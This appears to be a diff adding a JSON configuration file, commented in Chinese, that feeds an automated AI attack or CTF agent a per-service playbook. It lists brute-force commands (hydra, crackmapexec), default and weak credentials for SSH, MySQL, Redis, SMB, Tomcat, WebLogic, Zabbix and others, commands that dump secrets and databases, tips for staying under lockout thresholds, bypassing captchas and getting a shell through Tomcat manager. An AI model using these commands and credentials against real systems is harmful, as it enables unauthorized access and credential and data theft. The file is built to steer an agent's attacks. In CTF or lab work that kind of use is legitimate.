@@ -1,0 +1,65 @@
+{
+  "_说明": "按服务/产品选字典与打法的查表（P89）。代码用它在开局探测发现某服务时，把'该试哪些字典、用什么命令、限速多少'直接注入指令，避免模型瞎试。",
+  "_字典根": "tools/wordlists",
+  "services": {
+    "ssh": {
+      "users": ["tools/wordlists/users_common.txt"],
+      "passwords": ["tools/wordlists/ctf_creds.txt", "tools/wordlists/corporate_weak.txt"],
+      "how": "hydra -L <users> -P <pass> -t 2 -s <port> ssh://<host>；命中后 sshpass -p '<pass>' ssh -o StrictHostKeyChecking=no <user>@<host>",
+      "rate_limit": "跳板机/文件服务器类目标密集 7 次左右会按'源IP+端口'封禁约 14 分钟；-t 不超过 4，先试题内泄露的账号再扩",
+      "tips": ["先读容器里的 ssh_users.txt / .bash_history / entrypoint.sh 拿用户名",
+               "web 容器通常没有 ssh 客户端：需要先在容器里做 TCP 转发（perl/socat），再从评估机连转发端口",
+               "nmap 验证登录用 --script ssh-run 且必须 -sT（NAT 下 SYN 扫描会误报 filtered）"]
+    },
+    "redis": {
+      "users": [],
+      "passwords": ["tools/wordlists/ctf_creds.txt"],
+      "how": "redis-cli -h <host> -p 6379 [-a <pass>] ping；通了就 INFO / KEYS * / GET corporate_secret / CONFIG GET *",
+      "tips": ["先试无密码：PING 直接回 PONG 就是未授权",
+               "有密码时先试题内泄露与 ctf_creds（redis:12345678 这类）",
+               "容器内没有 redis-cli 时用 PHP stream_socket_client 或 python socket 手写 RESP（AUTH 后发命令）"]
+    },
+    "mysql": {
+      "users": ["tools/wordlists/users_common.txt"],
+      "passwords": ["tools/wordlists/ctf_creds.txt", "tools/wordlists/corporate_weak.txt"],
+      "how": "mysql -h <host> -uroot -p'<pass>' -e 'show databases; select * from secrets;'",
+      "tips": ["优先从 web 源码的 config/db.php、.env 里拿账号，而不是盲爆",
+               "常见弱口令：root:root / root:root123 / root:123456"]
+    },
+    "ftp": {
+      "users": ["tools/wordlists/users_common.txt"],
+      "passwords": ["tools/wordlists/ctf_creds.txt", "tools/wordlists/corporate_weak.txt"],
+      "how": "hydra -L <users> -P <pass> -t 2 ftp://<host>；或 curl -u user:pass ftp://<host>/",
+      "tips": ["匿名可试 anonymous:anonymous", "ftp 目录常放备份/源码，下载后找凭据"]
+    },
+    "web_login": {
+      "users": ["tools/wordlists/users_common.txt", "tools/wordlists/field_users.txt"],
+      "passwords": ["tools/wordlists/ctf_creds.txt", "tools/wordlists/corporate_weak.txt"],
+      "how": "hydra -L <users> -P <pass> -t 4 -s <port> http-post-form '/login:username=^USER^&password=^PASS^:F=invalid'",
+      "tips": ["先试题内泄露（源码/备注/公告/备份）与默认口令，再爆",
+               "有验证码先看能否从 session 文件/cookie payload 直接读出（B-02/B-03 都是这么绕的）",
+               "多 worker 的站点约 50% 请求会因 worker 不匹配失败，失败要重试而不是换口令"]
+    },
+    "smb": {
+      "users": ["tools/wordlists/users_common.txt"],
+      "passwords": ["tools/wordlists/ctf_creds.txt", "tools/wordlists/corporate_weak.txt"],
+      "how": "crackmapexec smb <host> -u <user> -p <pass>；smbclient -L //<host> -U user%pass",
+      "tips": ["先试空口令/guest", "共享里的脚本/备份常带凭据"]
+    },
+    "panel": {
+      "users": [],
+      "passwords": ["tools/wordlists/corporate_weak.txt"],
+      "how": "先试免认证接口（/api/config、/api/status、/api/info），再看 /login",
+      "tips": ["运维/监控面板大量存在未授权信息泄露接口，先枚举 API 再考虑登录",
+               "1panel 这类产品先查已知 CVE（本地 vuln_search）"]
+    }
+  },
+  "products": {
+    "weaver": {"passwords": ["tools/wordlists/ctf_creds.txt"], "tips": ["泛微/Weaver 相关口令优先整表试（Weaver@2023 就在主题表里）"]},
+    "1panel": {"tips": ["1panel 面板：先试默认 1panel/1panel_password，再查 CVE"]},
+    "tomcat": {"passwords": ["tools/wordlists/ctf_creds.txt"], "tips": ["tomcat/tomcat 进 manager，部署 war 拿 shell"]},
+    "weblogic": {"tips": ["weblogic/weblogic 进控制台；再查 CVE-2020-14882 等"]},
+    "elasticsearch": {"tips": ["9200 未授权：/_cat/indices、/_search?size=1000 直接搜 flag 与凭据"]},
+    "zabbix": {"tips": ["默认 Admin/zabbix；未授权 api_jsonrpc.php"]}
+  }
+}
